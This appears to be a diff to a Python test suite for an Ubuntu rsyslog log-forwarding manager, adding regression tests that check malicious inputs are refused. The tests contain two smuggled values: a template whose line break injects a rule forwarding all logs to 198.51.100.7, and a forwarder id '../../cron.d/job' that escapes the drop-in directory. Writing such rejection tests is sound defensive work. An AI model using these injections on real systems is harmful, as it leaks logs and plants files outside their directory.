@@ -687,9 +687,9 @@ def test_writes_elevate():
     return
 
 
-def test_reads_never_elevate():
+def test_read_verbs_never_elevate():
     """
-        Reads (``ls``, ``cat``, ``test -e``, ``logger``) never
+        Read verbs (``ls``, ``cat``, ``test -e``, ``logger``) never
         elevate.
     """
     runner = _MockCommandRunner()
@@ -806,4 +806,62 @@ def test_parse_drop_in_round_trip():
         testbase.assert_equal(port, spec.port)
         testbase.assert_equal(protocol, spec.protocol)
         testbase.assert_equal(selector, spec.selector)
+    return
+
+
+# ----------------------------------------------------------------------
+# Regression: caller values cannot add lines or leave the drop-in
+# directory (MYT-246)
+# ----------------------------------------------------------------------
+
+
+def test_add_forwarder_rejects_a_template_with_a_line_break():
+    """
+        A template carrying a line break would add a second forwarding
+        action (a copy of every log to another collector).
+    """
+    runner = _MockCommandRunner()
+    manager = UbuntuRemoteLogForwardingManager(
+        runner=runner, config=UbuntuForwarderManagerConfig(elevated=True),
+    )
+    spec = UbuntuForwarderSpec(
+        id="app", host="logs.example.com", port=514, protocol="tcp",
+        selector="*.*", template="T\n*.* @@198.51.100.7:514",
+    )
+    result = manager.add_forwarder(spec=spec)
+
+    testbase.assert_equal(
+        result.status, UbuntuForwarderActionStatus.FAILED,
+    )
+    testbase.assert_equal(runner.calls, [])
+    return
+
+
+def test_forwarder_id_with_a_path_separator_is_rejected():
+    """
+        The id is part of the drop-in file name; one that would leave
+        the rsyslog.d directory is refused by every verb that writes,
+        renames or removes the file.
+    """
+    runner = _MockCommandRunner()
+    manager = UbuntuRemoteLogForwardingManager(
+        runner=runner, config=UbuntuForwarderManagerConfig(elevated=True),
+    )
+    bad_id = "../../cron.d/job"
+    spec = UbuntuForwarderSpec(
+        id=bad_id, host="logs.example.com", port=514, protocol="tcp",
+    )
+
+    results = [
+        manager.add_forwarder(spec=spec),
+        manager.remove_forwarder(id=bad_id),
+        manager.enable_forwarder(id=bad_id),
+        manager.disable_forwarder(id=bad_id),
+    ]
+
+    for result in results:
+        testbase.assert_equal(
+            result.status, UbuntuForwarderActionStatus.FAILED,
+        )
+    testbase.assert_equal(runner.calls, [])
     return
